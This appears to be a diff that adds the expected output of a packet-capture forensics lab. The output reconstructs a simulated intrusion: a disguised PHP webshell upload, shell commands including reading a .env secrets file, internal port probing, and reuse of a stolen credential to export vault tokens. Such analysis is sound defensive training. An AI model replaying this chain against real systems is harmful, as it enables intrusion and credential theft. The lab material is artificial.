@@ -1,0 +1,175 @@
+=== MALFORMED CHECK ===
+0
+=== LAB 1A: SHA256 & CAPINFOS ===
+a2a2ca0119b17152457a85d7cad01375d3cd18c39ec4f0ee91b7f34f3abbb223  lesson42_webshell_pivot_creds.pcapng
+File name:           lesson42_webshell_pivot_creds.pcapng
+Number of packets:   129
+File size:           17 kB
+Capture duration:    78.113000 seconds
+Earliest packet time: 2026-12-21 09:15:00.000000
+Latest packet time:   2026-12-21 09:16:18.113000
+=== LAB 1B: IP CONVERSATIONS ===
+================================================================================
+IPv4 Conversations
+Filter:<No Filter>
+                                               |       <-      | |       ->      | |     Total     |    Relative    |   Duration   |
+                                               | Frames  Bytes | | Frames  Bytes | | Frames  Bytes |      Start     |              |
+203.0.113.91         <-> 172.16.50.10              20 2674 bytes      30 2913 bytes      50 5587 bytes    18.000000000        60.1130
+198.51.100.14        <-> 172.16.50.10              16 1807 bytes      24 1909 bytes      40 3716 bytes     0.000000000        71.1130
+198.51.100.29        <-> 172.16.50.10               8 940 bytes      12 947 bytes      20 1887 bytes     7.200000000         3.3130
+172.16.50.10         <-> 10.50.20.25                8 1016 bytes      11 784 bytes      19 1800 bytes    52.000000000        12.1130
+================================================================================
+=== LAB 1C: HTTP REQUEST TIMELINE ===
+4	Dec 21, 2026 09:15:00.031000000 UTC	198.51.100.14	172.16.50.10	GET	/
+14	Dec 21, 2026 09:15:02.531000000 UTC	198.51.100.14	172.16.50.10	GET	/pricing
+24	Dec 21, 2026 09:15:04.131000000 UTC	198.51.100.14	172.16.50.10	GET	/assets/logo.png
+34	Dec 21, 2026 09:15:07.231000000 UTC	198.51.100.29	172.16.50.10	GET	/
+44	Dec 21, 2026 09:15:10.431000000 UTC	198.51.100.29	172.16.50.10	GET	/pricing
+54	Dec 21, 2026 09:15:18.031000000 UTC	203.0.113.91	172.16.50.10	POST	/admin/upload.php
+64	Dec 21, 2026 09:15:26.031000000 UTC	203.0.113.91	172.16.50.10	POST	/uploads/health_check.php
+74	Dec 21, 2026 09:15:34.031000000 UTC	203.0.113.91	172.16.50.10	POST	/uploads/health_check.php
+84	Dec 21, 2026 09:15:43.031000000 UTC	203.0.113.91	172.16.50.10	POST	/uploads/health_check.php
+103	Dec 21, 2026 09:16:04.031000000 UTC	172.16.50.10	10.50.20.25	GET	/internal/api/export_creds
+113	Dec 21, 2026 09:16:11.031000000 UTC	198.51.100.14	172.16.50.10	GET	/pricing
+123	Dec 21, 2026 09:16:18.031000000 UTC	203.0.113.91	172.16.50.10	GET	/uploads/health_check.php?dl=vault_dump.json
+=== LAB 1D: WEBSHELL COMMANDS (URLENCODED FORM) & .ENV STREAM ===
+64	6	203.0.113.91	cmd	id
+66	6	172.16.50.10		
+74	7	203.0.113.91	cmd	ip addr
+76	7	172.16.50.10		
+84	8	203.0.113.91	cmd	cat /var/www/app/.env
+86	8	172.16.50.10		
+
+===================================================================
+Follow: tcp,ascii
+Filter: tcp.stream eq 8
+Node 0: 203.0.113.91:49209
+Node 1: 172.16.50.10:80
+200
+POST /uploads/health_check.php HTTP/1.1
+Host: 172.16.50.10
+User-Agent: curl/8.5.0
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 25
+Connection: close
+
+cmd=cat+/var/www/app/.env
+	287
+HTTP/1.1 200 OK
+Server: Apache/2.4.58 (Ubuntu)
+Content-Type: text/plain
+Content-Length: 170
+Connection: close
+
+APP_ENV=production
+APP_HOST=172.16.50.10
+INTERNAL_API_URL=http://10.50.20.25:8080/internal/api/export_creds
+VAULT_SVC_USER=svc_app_sync
+VAULT_SVC_PASS=ECA-Lab-Sync-2026!
+
+===================================================================
+=== LAB 2A: EAST-WEST DMZ TO INTERNAL PORT PROBES ===
+91	Dec 21, 2026 09:15:52.000000000 UTC	172.16.50.10	49210	10.50.20.25	22	··········S·
+92	Dec 21, 2026 09:15:52.006000000 UTC	10.50.20.25	22	172.16.50.10	49210	·······A·R··
+93	Dec 21, 2026 09:15:53.000000000 UTC	172.16.50.10	49211	10.50.20.25	3306	··········S·
+94	Dec 21, 2026 09:15:53.006000000 UTC	10.50.20.25	3306	172.16.50.10	49211	·······A·R··
+95	Dec 21, 2026 09:15:54.000000000 UTC	172.16.50.10	49212	10.50.20.25	5432	··········S·
+96	Dec 21, 2026 09:15:54.006000000 UTC	10.50.20.25	5432	172.16.50.10	49212	·······A·R··
+97	Dec 21, 2026 09:15:55.000000000 UTC	172.16.50.10	49213	10.50.20.25	8080	··········S·
+98	Dec 21, 2026 09:15:55.008000000 UTC	10.50.20.25	8080	172.16.50.10	49213	·······A··S·
+99	Dec 21, 2026 09:15:55.014000000 UTC	172.16.50.10	49213	10.50.20.25	8080	·········R··
+100	Dec 21, 2026 09:16:04.000000000 UTC	172.16.50.10	49214	10.50.20.25	8080	··········S·
+101	Dec 21, 2026 09:16:04.012000000 UTC	10.50.20.25	8080	172.16.50.10	49214	·······A··S·
+=== LAB 2B: BASIC AUTH HEADER & BASE64 DECODE ===
+103	172.16.50.10	10.50.20.25	8080	/internal/api/export_creds	Basic c3ZjX2FwcF9zeW5jOkVDQS1MYWItU3luYy0yMDI2IQ==
+svc_app_sync:ECA-Lab-Sync-2026!
+=== LAB 2C: HARVESTED CREDENTIALS STREAM (TCP STREAM 13) ===
+13
+
+===================================================================
+Follow: tcp,ascii
+Filter: tcp.stream eq 13
+Node 0: 172.16.50.10:49214
+Node 1: 10.50.20.25:8080
+190
+GET /internal/api/export_creds HTTP/1.1
+Host: 10.50.20.25:8080
+User-Agent: curl/8.5.0
+Accept: */*
+Authorization: Basic c3ZjX2FwcF9zeW5jOkVDQS1MYWItU3luYy0yMDI2IQ==
+Connection: close
+
+
+	584
+HTTP/1.1 200 OK
+Server: Apache/2.4.58 (Ubuntu)
+Content-Type: application/json
+Content-Length: 461
+Connection: close
+
+{
+  "marker": "ECA-CS2-CREDS-HARVESTED",
+  "vault_host": "10.50.20.25",
+  "exported_by": "svc_app_sync",
+  "records": [
+    {
+      "account": "admin_ops",
+      "token": "eca_tok_admin_9f41b2c8",
+      "scope": "domain:admin"
+    },
+    {
+      "account": "db_readonly",
+      "token": "eca_tok_dbro_7a30e5d1",
+      "scope": "db:read"
+    },
+    {
+      "account": "backup_svc",
+      "token": "eca_tok_bkp_4c88f109",
+      "scope": "vault:backup"
+    }
+  ]
+}
+===================================================================
+=== LAB 3A: EXPORT HTTP OBJECTS & SHA256 ===
+total 64K
+-rw-r--r-- 1 box box 126 Dec 21 07:08 %2f
+-rw-r--r-- 1 box box 126 Dec 21 07:08 %2f(1)
+-rw-r--r-- 1 box box 461 Dec 21 07:08 export_creds
+-rw-r--r-- 1 box box  54 Dec 21 07:08 health_check(1).php
+-rw-r--r-- 1 box box  11 Dec 21 07:08 health_check(2).php
+-rw-r--r-- 1 box box 162 Dec 21 07:08 health_check(3).php
+-rw-r--r-- 1 box box  25 Dec 21 07:08 health_check(4).php
+-rw-r--r-- 1 box box 170 Dec 21 07:08 health_check(5).php
+-rw-r--r-- 1 box box   6 Dec 21 07:08 health_check.php
+-rw-r--r-- 1 box box 461 Dec 21 07:08 health_check.php%3fdl=vault_dump.json
+-rw-r--r-- 1 box box  69 Dec 21 07:08 logo.png
+-rw-r--r-- 1 box box 120 Dec 21 07:08 pricing
+-rw-r--r-- 1 box box 120 Dec 21 07:08 pricing(1)
+-rw-r--r-- 1 box box 120 Dec 21 07:08 pricing(2)
+-rw-r--r-- 1 box box  91 Dec 21 07:08 upload(1).php
+-rw-r--r-- 1 box box 388 Dec 21 07:08 upload.php
+a2b08d5785bcd050e58c84558e8721d5fa9365114cdaa361bcc606efe178885a  carved_webshell/upload.php
+1e90769a51727bf455399c016a6e89deee6189d3d3fb15645672d7e3b073b4b6  carved_webshell/export_creds
+bfa20a876f14a54cbf5e78a6679f4f3c6bce0641d1d4cd2af02daa167a987bc5  carved_webshell/health_check.php
+1e90769a51727bf455399c016a6e89deee6189d3d3fb15645672d7e3b073b4b6  carved_webshell/health_check.php%3fdl=vault_dump.json
+=== LAB 3B: AUTOMATED KILL-CHAIN RECONSTRUCTION ===
+========================================================================
+  CASE STUDY 2: WEB SHELL TO INTERNAL PIVOT RECONSTRUCTION REPORT
+========================================================================
+Attacker: 203.0.113.91  ->  DMZ: 172.16.50.10  ->  Internal: 10.50.20.25
+Web Shell Commands Executed (3):
+  [Frame  64] cmd=id
+  [Frame  74] cmd=ip addr
+  [Frame  84] cmd=cat /var/www/app/.env
+Internal Port Probes (172.16.50.10 -> 10.50.20.25):
+  TCP/22    -> CLOSED (RST-ACK)
+  TCP/3306  -> CLOSED (RST-ACK)
+  TCP/5432  -> CLOSED (RST-ACK)
+  TCP/8080  -> OPEN (SYN-ACK)
+Decoded Stolen Credentials Reused on Internal API:
+  [Frame 103] 10.50.20.25:8080/internal/api/export_creds  =>  svc_app_sync:ECA-Lab-Sync-2026!
+Harvested Vault Tokens (3 records, marker ECA-CS2-CREDS-HARVESTED):
+  - admin_ops    | eca_tok_admin_9f41b2c8 | domain:admin
+  - db_readonly  | eca_tok_dbro_7a30e5d1 | db:read
+  - backup_svc   | eca_tok_bkp_4c88f109 | vault:backup
+Saved structured JSON report -> cs2_webshell_pivot_report.json (10 kill-chain events)
